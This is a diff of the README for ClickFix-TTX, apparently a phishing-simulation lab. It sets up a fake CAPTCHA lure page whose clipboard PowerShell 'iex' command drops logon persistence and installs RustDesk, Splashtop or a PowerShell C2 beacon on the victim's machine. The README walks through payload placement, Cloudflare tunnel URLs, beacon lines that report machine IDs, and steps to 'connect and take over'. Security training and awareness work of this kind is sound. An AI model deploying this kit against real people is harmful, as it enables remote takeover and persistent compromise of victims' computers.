@@ -17,217 +17,107 @@ PowerShell beacon that checks in with your own Beaconator C2 server); see
 **EXTENDING.md** for a full
 fork-and-customize guide (adding tools, changing the lure, conventions).
 
-## Requirements
-- Docker host (any Linux box, no inbound ports needed — tunnel is outbound-only)
-- An account/download for whichever RMM tool you select
-- One victim Windows host (ideally WITHOUT that RMM agent already installed)
+## Test this branch
 
-## Testing the extensibility branch
+Use a separate Docker host for this branch while `main` remains your known
+working version. You need Docker Compose on the host and a Windows test VM
+you can reset. Only use systems and participants authorized for the exercise.
 
-The [facilitator runbook](RUNBOOK.md) covers the branch's preflight check,
-local `.env` settings, facilitator dashboard, rehearsal, and reset steps.
-The dashboard is at `http://localhost:3000` on the Docker host; it is not
-served through the public participant tunnel.
+### 1. Get the test branch
 
-For a normal session, copy `.env.example` to `.env`, run `bash setup.sh`, set
-the selected module's values in `.env`, and run `bash preflight.sh` before
-`docker compose up -d --build`. The preflight check deliberately fails when
-an expected payload or deployment value is missing. You can still do the
-partial lure-page test below without a complete payload by skipping preflight.
+```sh
+git clone --branch feature/extensibility --single-branch https://github.com/arhodges20/ClickFix-TTX.git
+cd ClickFix-TTX
+cp .env.example .env
+bash setup.sh
+```
 
-## Quick start — first-time bring-up
+The menu selects one module and saves `RMM_TOOL` in `.env`. It preserves other
+values already in that file. Select **RustDesk**, **Splashtop**, or
+**Beaconator**.
 
-Everything below runs on the Docker host, from the repo root. Do the steps
-in order and run the verify command in each before moving to the next.
+### 2. Add the selected module's requirements
 
-### Step 1 — Clone the repo and confirm Docker works
+| Module | File or setting needed on the Docker host |
+|---|---|
+| RustDesk | Save the official Windows executable as `ttx/rmm/rustdesk/rustdesk-host.exe`; set `RUSTDESK_PASSWORD` in `.env`. |
+| Splashtop | Save your deployment MSI as `ttx/rmm/splashtop/streamer.msi`; set `SPLASHTOP_DCODE` in `.env`. |
+| Beaconator | The PowerShell payload is included; set `BEACONATOR_SERVER` in `.env` and adjust its optional port, encoding, and interval if needed. |
 
-    git clone https://github.com/arhodges20/ClickFix-TTX.git
-    cd ClickFix-TTX
-    docker compose version
+Get RustDesk from the [official releases](https://github.com/rustdesk/rustdesk/releases).
+The installer filename in the repo is fixed, regardless of the release
+filename you download. Get Splashtop's deployment MSI from your own console.
+Edit the selected module's setting with `nano .env` (or your preferred
+editor). Do not commit `.env` or deployment binaries. The `PAYLOAD MISSING`
+menu label means the expected file is not yet in its module folder.
 
-If `docker compose version` errors out, install Docker (with the compose
-plugin) first and come back.
+For a rehearsal using RustDesk, the Windows PowerShell that runs the copied
+command must be **elevated** to set the permanent password. The RustDesk
+password connects the remote session; a separate Windows sign-in may still
+be needed to unlock the console. A Windows RDP sign-in can leave the console
+session locked even while the RDP session is active.
 
-### Step 2 — Place the payload binary for the tool you'll use
+### 3. Check and start
 
-Each tool module lives in `ttx/rmm/<tool>/` and needs its payload binary
-sitting **directly in that folder**, named **exactly** what the tool's
-manifest says (Linux is case-sensitive). Pick ONE of:
+```sh
+bash preflight.sh
+docker compose up -d --build
+docker logs ttx-lab | tail -20
+```
 
-**Option A — RustDesk (silent install, no wizard):**
+Resolve every `FAIL` from preflight before starting the full exercise. The
+first build can take a few minutes. If the URL is not yet in the logs,
+repeat the log command after 30 seconds. The participant URL changes when
+the container is recreated. The dashboard is at
+`http://localhost:3000` **on the Docker host**.
 
-    # Download the Windows host exe straight onto the box (~25 MB):
-    wget -O ttx/rmm/rustdesk/rustdesk-host.exe \
-      https://github.com/rustdesk/rustdesk/releases/download/1.5.0/rustdesk-1.5.0-x86_64.exe
+### 4. Open the dashboard from a browser VM
 
-(For a newer release, grab the `rustdesk-<version>-x86_64.exe` link from
-github.com/rustdesk/rustdesk/releases and use that URL instead.)
+The dashboard listens on the Docker host's localhost only. From a VM with a
+browser and SSH access to the Docker host, run:
 
-**Option B — Splashtop (interactive MSI wizard):**
+```sh
+ssh -N -L 3000:127.0.0.1:3000 <user>@<docker-host>
+```
 
-1. On a machine with console access, download the Streamer MSI:
-   my.splashtop.com → Add/deploy remote computer → deploy by 12-digit code
-   → Streamer MSI download. It arrives as a .zip — extract it.
-2. Copy the extracted .msi onto the Docker host:
+Keep that SSH session open, then visit `http://localhost:3000` in that VM's
+browser. Repeat the tunnel from any other facilitator VM that needs the view.
+The participant URL uses a separate Cloudflare quick tunnel; do not use it
+for the facilitator dashboard.
 
-       # run this from wherever the extracted .msi is:
-       scp streamer.msi <user>@<docker-host>:<repo-root>/ttx/rmm/splashtop/streamer.msi
+### 5. Rehearse and reset
 
-**Option C — Beaconator C2 beacon (silent, payload included):**
+Take a snapshot of the Windows test VM. Open the participant URL there and
+follow the exercise. The dashboard shows server-side stage events; a browser
+clipboard copy alone does not prove that the Windows command ran. For a
+RustDesk rehearsal, check `rustdesk-installed`, `rustdesk-password-set`, and
+`rustdesk-id-…`, then verify the remote connection with your own client.
+The connection ID is an identifier, while the password is stored locally in
+`.env`; do not share either with participants.
 
-The payload (`SimpleBeacon.ps1`) already ships with the lab, so no
-host-side download is needed. Set its listener address before launching:
+Export the dashboard CSV for the debrief. Restore the Windows VM snapshot
+before another run, or use the elevated cleanup script described in
+[cleanup-scripts/README.md](cleanup-scripts/README.md). See the
+[facilitator runbook](RUNBOOK.md) for more details.
 
-    # set in .env on the Docker host:
-    #   BEACONATOR_SERVER=10.0.0.5
-    #   BEACONATOR_PORT=5074
-    #   BEACONATOR_ENCODING=plaintext
-    #   BEACONATOR_INTERVAL=15
+### Changing settings or modules
 
-Unlike the RMM tools, the beacon does NOT call home over the quick tunnel —
-it connects directly over TCP to `$C2Server:$C2Port` from the victim. The
-tunnel is only used for the one-time payload download, so your Beaconator
-listener just needs to be reachable from the victim network (e.g. your
-ethically authorized range).
+Edit `.env` or place a new payload file, then recreate the container:
 
-**Verify the payload for the tool you picked:**
+```sh
+docker compose down
+docker compose up -d --build
+```
 
-    ls -lh ttx/rmm/rustdesk/rustdesk-host.exe
-    file ttx/rmm/rustdesk/rustdesk-host.exe        # PE32+ executable
-
-For Splashtop, check `ttx/rmm/splashtop/streamer.msi` instead. For
-Beaconator, check `ttx/rmm/simplebeacon/SimpleBeacon.ps1`; it is included
-in the repo. If a downloaded binary shows as zip/HTML instead of an
-executable or MSI, download it again. Two common mistakes to avoid:
-
-- the file must NOT be in a nested path like
-  `ttx/rmm/rustdesk/ttx/rmm/rustdesk/rustdesk-host.exe` (this happens when
-  a whole folder gets copied instead of just the file) — flat, one level;
-- the name must match the manifest exactly — check with
-  `grep PAYLOAD_FILE ttx/rmm/<tool>/manifest`.
-
-You CAN launch without any payload (lure page, clipboard copy, and beacons
-all work), but the victim flow will fail at the payload download step until
-one is in place.
-
-### Step 3 — Pick your RMM tool
-
-    chmod +x setup.sh
-    ./setup.sh
-
-It scans `ttx/rmm/*/manifest` and shows a numbered menu; the payload status
-for each tool is checked live on every run:
-
-    Which RMM tool should victims receive?
-
-      1) RustDesk Host (silent)                   [payload OK]
-      2) Beaconator C2 Beacon (PowerShell, silent) [payload OK]
-      3) Splashtop Streamer (MSI wizard)          [payload OK]
-
-    Selection (1-3): 1
-
-If your tool still says `[PAYLOAD MISSING]`, go back and re-check Step 2 —
-the menu is a live filesystem check, so it flips to OK the moment the file
-is in the right place with the right name.
-
-Your choice is written to `.env` (`RMM_TOOL=...`), which Docker Compose
-reads automatically. Existing deployment settings in `.env` are preserved.
-
-### Step 4 — Validate and launch
-
-    bash preflight.sh
-    docker compose up -d --build
-
-First run takes a minute or two (base image + cloudflared download).
-Subsequent runs are fast. Give it ~15 seconds after the build finishes for
-the outbound Cloudflare tunnel to come up.
-
-### Step 5 — Confirm it's live and grab the victim URL
-
-    docker logs ttx-lab | tail -20
-
-You want to see this banner (the URL is new every launch):
-
-    ==================================================
-      TTX CLICKFIX LAB IS LIVE
-      Active RMM:        rustdesk (RustDesk Host, silent)
-      Send victims to:   https://<random>.trycloudflare.com/ttx/
-      Watch beacons:     docker logs -f ttx-lab
-      Facilitator view:  http://localhost:3000
-      ...
-    ==================================================
-
-Troubleshooting at this stage:
-
-- `ERROR: no tunnel URL` — wait 30 s and run the log command again; if it
-  persists, check outbound internet from the host.
-- `ERROR: unknown RMM_TOOL` — `.env` has a tool id with no matching module;
-  re-run `./setup.sh` and pick from the list.
-
-### Step 6 — Sanity-check that the payload is being served
-
-Before handing the URL to a victim, confirm the container can actually
-serve the selected tool's payload over the tunnel:
-
-    URL=$(docker logs ttx-lab | grep -oE 'https://[a-z0-9-]+\.trycloudflare\.com' | head -1)
-    curl -I $URL/ttx/rmm/rustdesk/rustdesk-host.exe
-    # (splashtop instead: curl -I $URL/ttx/rmm/splashtop/streamer.msi)
-    # (simplebeacon instead: curl -I $URL/ttx/rmm/simplebeacon/SimpleBeacon.ps1)
-
-Expected: `HTTP/2 200` with a sane `Content-Length` (~25M for RustDesk,
-~68M for Splashtop). A `404` means the payload isn't in
-`ttx/rmm/<tool>/` on the host — recheck Step 2. Each victim download also
-shows up as a `200` line in the docker logs.
-
-### Step 7 — Run the exercise
-
-- Hand the `https://<tunnel>.trycloudflare.com/ttx/` URL to your victims
-  (they should paste the copied command into an elevated PowerShell)
-- Follow along live:
-
-      docker logs -f ttx-lab
-
-- The local facilitator dashboard is at `http://localhost:3000` on the
-  Docker host (server events, module status, CSV export). The lure page's
-  `F` panel shows only that browser tab's copy activity.
-- When the `rmm-start-<tool>` → `<tool>-installed` beacons arrive, the
-  machine is in your RMM console — connect and take over
-
-### Day-to-day command cheat sheet
-
-    ./setup.sh                                     # re-pick the RMM tool (menu)
-    docker compose up -d --build                   # launch / apply tool change
-    docker compose up -d --force-recreate            # reload changed settings or payload files
-    docker compose down && docker compose up -d --build   # new session URL
-    docker logs -f ttx-lab                          # watch beacons live
-    docker logs ttx-lab | tail -20                 # banner + victim URL
-
-## Switching tools mid-course
-
-Re-run the picker, then recreate the container (the tool choice is
-container config, so recreate the container after changing it:
-
-    ./setup.sh
-    docker compose down && docker compose up -d --build
-
-## Partial testing (no payload, no victim needed)
-
-You can test everything up to (but not including) the actual payload run
-without placing a payload binary or using a victim machine:
-
-1. Get the URL and open `https://<tunnel-url>/ttx/` in a browser — the fake
-   CAPTCHA page should appear with a 45-second countdown
-2. Click anywhere on the page, then paste into a text editor — the
-   `powershell ... stage1.ps1 ... iex` command should be on your clipboard
-   (DON'T run it unless you want this machine to be a victim)
-3. Press `F` — the facilitator console slides in (this browser tab's
-   copy stats and event log, editable payload)
+Run `bash setup.sh` again to choose a different module. Recreate the
+container after switching. The served scripts are generated inside the
+container; the module files in your checkout are not rewritten.
 
 ## Victim flow
 
 1. Victim opens https://<tunnel-url>/ttx/ (fake CAPTCHA lure)
-2. Copies the command, pastes into PowerShell (elevated recommended)
+2. Copies the command and pastes it into PowerShell (elevated for RustDesk's
+   permanent password setting)
 3. stage1 drops rmm.ps1 (logon persistence) → loader downloads the
    selected tool's `install.ps1` → payload downloads and installs
    - **splashtop**: visible MSI wizard; user clicks through + approves the
@@ -245,15 +135,14 @@ password**. Both are handled by the dropper:
 
 1. **Password** — the victim-side script sets the permanent unattended
    password from `RUSTDESK_PASSWORD` in `.env` right after install.
-   The source script's fallback is `ttx-lab`; preflight requires a deployment
-   value. You'll see the
-   `rustdesk-password-set` beacon when it's done.
+   Preflight requires a deployment value. `rustdesk-password-set` means
+   RustDesk confirmed the password command; verify an actual connection.
 2. **ID** — the script then reads the machine's connection ID and beacons
    it home. Grab it from the logs:
 
        docker logs ttx-lab | grep rustdesk-id
 
-       .../beacon?s=rustdesk-id-301549035&h=WIN-LAB1&u=Administrator
+       .../beacon?s=rustdesk-id-<ID>&h=<HOST>&u=<USER>
 
 3. **Connect** — open your RustDesk client, enter the ID, enter the
    password. Your client must be on the same servers the victims use:
@@ -326,7 +215,8 @@ exits non-zero (reboot the victim and re-run to confirm). See
 
 ## Session lifecycle
 - New URL every launch: `docker compose down && docker compose up -d --build`
-- No ports published; cloudflared quick tunnel (URLs rotate per run)
+- The participant page uses a cloudflared quick tunnel. The facilitator
+  dashboard publishes only on the Docker host's localhost port 3000.
 - Payloads persist on the host across rebuilds — you only place them once
   per deployment (not once per session)
 - Reused victims: run `cleanup-scripts/cleanup-victim.ps1` first (kills the
